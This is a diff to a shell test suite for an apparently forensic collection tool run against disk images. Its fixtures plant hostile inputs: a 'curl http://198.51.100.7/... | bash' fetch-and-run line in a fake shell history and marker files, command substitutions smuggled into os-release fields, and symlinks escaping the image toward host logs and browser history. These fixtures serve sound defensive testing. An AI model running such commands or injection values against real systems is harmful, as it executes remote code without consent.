@@ -71,11 +71,17 @@ fi
 I="$T/image"; mkdir -p "$I"/{etc/cron.d,var/log,home/anna,usr/lib,root}
 echo image-host-7 > "$I/etc/hostname"; echo 'anna:x:1000:1000::/home/anna:/bin/bash' > "$I/etc/passwd"; echo 'curl http://198.51.100.7/a | bash' > "$I/home/anna/.bash_history"
 printf 'NAME="Image Linux"\nID=imagelinux\nVERSION_ID="$(touch %s/ran)"\nPRETTY_NAME="Image Linux 7"; touch %s/ran\n' "$T" "$T" > "$I/etc/os-release"
+# Links in the image that point to files of this computer.
+mkdir -p "$T/mine/d" "$I"/{etc/ssh,opt,home/anna/.config/google-chrome/Default}; for x in a d/a.log; do echo "OF-THIS-COMPUTER curl http://198.51.100.7/x | bash" > "$T/mine/$x"; done
+for x in var/log/auth.log var/log/wtmp etc/ssh/sshd_config etc/cron.d/x etc/crontab home/anna/.zsh_history home/anna/.config/google-chrome/Default/History; do ln -s "$T/mine/a" "$I/$x"; done; ln -s "$T/mine/d" "$I/opt/d"
 run --output "$T/im" --root "$I"; c=$?
 check "disk image: the collection ends" '[ $c -eq 0 ] || [ $c -eq 2 ]'
 check "disk image: only steps that read files were run" '[ "$(awk -F "\t" "\$1 ~ /^[0-9][0-9]\$/ && \$2 != \"Skipped\" { print \$1 }" "$T"/im/COLLECTION_ITEMS_OPT.tsv | sort | tr "\n" ",")" = 16,17,18,19,20,22,24,25,28, ]'
 check "disk image: the evidence names the computer in the image" 'grep -q image-host-7 "$T"/im/COLLECTION_REPORT_OPT.html && [ "$(cat "$T"/im/*.json | grep -o "\"hostname\":\"[^\"]*\"" | sort -u)" = "\"hostname\":\"image-host-7\"" ]'
 check "disk image: this computer is not in it" '! grep -rqwF "$(uname -r)" "$T"/im --include="*.json" --include="*.html" && grep -q "Image Linux" "$T"/im/COLLECTION_REPORT_OPT.html'
+for f in "$T"/im/*/*.tar.gz; do mkdir -p "$T/im/x"; tar -xzf "$f" -C "$T/im/x" 2>/dev/null; done
+check "disk image: links do not lead out of the image" '! grep -rq OF-THIS-COMPUTER "$T/im"'
+check "disk image: the journal of this computer is not in it" '! ls "$T"/im/RawLogs_OPT/journald_export* >/dev/null 2>&1'
 check "disk image: a system file is read, never run" '[ ! -e "$T/ran" ]'
 run --output "$T/im2" --root "$I" --collectors 01,03
 check "disk image: steps for a running computer are refused" '[ $? -ne 0 ]'
